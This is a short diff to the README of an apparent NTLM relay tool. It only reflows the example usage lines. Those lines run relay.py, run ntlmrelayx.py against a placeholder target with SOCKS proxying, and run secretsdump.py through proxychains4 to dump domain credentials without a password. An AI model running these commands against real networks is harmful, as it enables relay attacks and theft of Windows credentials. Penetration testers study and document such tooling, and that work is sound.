@@ -22,6 +22,11 @@ The server can be configured with command-line options or environment variables:
 
 
 Example Usage:
-Terminal 1 sudo python3 relay.py
-Terminal 2 sudo python3 ntlmrelayx.py -t <protocol>://<target-ip> -debug -smb2support -socks -socks-address 127.0.0.1 -socks-port 1080
-Terminal 3 proxychains4 secretsdump.py domain/username@>target-ip> -no-pass
+Terminal 1 
+sudo python3 relay.py
+
+Terminal 2 sudo python3 
+ntlmrelayx.py -t <protocol>://<target-ip> -debug -smb2support -socks -socks-address 127.0.0.1 -socks-port 1080
+
+Terminal 3 
+proxychains4 secretsdump.py domain/username@>target-ip> -no-pass
